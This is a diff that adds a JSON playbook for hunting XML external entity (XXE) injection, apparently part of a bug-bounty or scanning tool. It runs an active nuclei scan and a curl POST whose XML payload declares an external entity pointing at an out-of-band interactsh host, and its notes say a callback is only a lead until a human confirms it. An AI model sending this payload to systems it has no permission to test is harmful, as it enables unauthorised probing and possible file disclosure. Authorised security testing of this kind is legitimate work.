@@ -1,0 +1,51 @@
+{
+ "id": "xxe",
+ "name": "XML external entity injection",
+ "bug_class": "xxe",
+ "source_skill": "hunt-xxe",
+ "summary": "XXE templates; blind cases need the OOB listener (freeday oob).",
+ "tech_hints": [
+  "xml",
+  "soap",
+  "svg",
+  "docx"
+ ],
+ "steps": [
+  {
+   "tool": "nuclei",
+   "active": true,
+   "argv": [
+    "-u",
+    "{target}",
+    "-tags",
+    "xxe",
+    "-silent",
+    "-o",
+    "{out}"
+   ]
+  },
+  {
+   "tool": "curl",
+   "active": true,
+   "argv": [
+    "-s",
+    "-m",
+    "20",
+    "-X",
+    "POST",
+    "-H",
+    "Content-Type: application/xml",
+    "--data",
+    "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"http://{oob}/xxe-probe\">]><r>&xxe;</r>",
+    "{target}",
+    "-o",
+    "{out}"
+   ],
+   "note": "v1.2 OOB seed: an interactsh callback means the parser resolved the external entity \u2014 a lead until a human confirms impact."
+  }
+ ],
+ "notes": [
+  "Blind XXE proof = an interactsh callback carrying the file content, confirmed by a human.",
+  "v1.2: the curl step seeds an external entity pointing at interactsh ({oob}); check the oob log after the run."
+ ]
+}
